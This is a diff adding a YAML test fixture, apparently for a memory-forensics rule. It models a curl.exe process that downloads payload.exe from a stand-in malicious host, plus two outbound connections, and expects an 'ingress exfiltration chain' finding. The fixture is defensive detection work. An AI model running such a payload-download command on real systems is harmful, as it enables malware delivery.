@@ -1,0 +1,9 @@
+description: ingress download then exfiltration chain on same entity
+artifacts:
+  process:
+    - {pid: 10000, ppid: 1234, name: curl.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 100000, cmdline: "curl.exe -o C:\\Temp\\tool.exe http://malicious.example.com/payload.exe", image_path: "C:\\Windows\\System32\\curl.exe"}
+  connection:
+    - {owner_pid: 10000, protocol: "TCPv4", local_addr: "10.0.0.5", local_port: 49209, remote_addr: "203.0.113.10", remote_port: 80, state: "ESTABLISHED"}
+    - {owner_pid: 10000, protocol: "TCPv4", local_addr: "10.0.0.5", local_port: 49210, remote_addr: "104.22.16.12", remote_port: 443, state: "ESTABLISHED"}
+expect:
+  findings: [memory.ingress_exfiltration_chain]
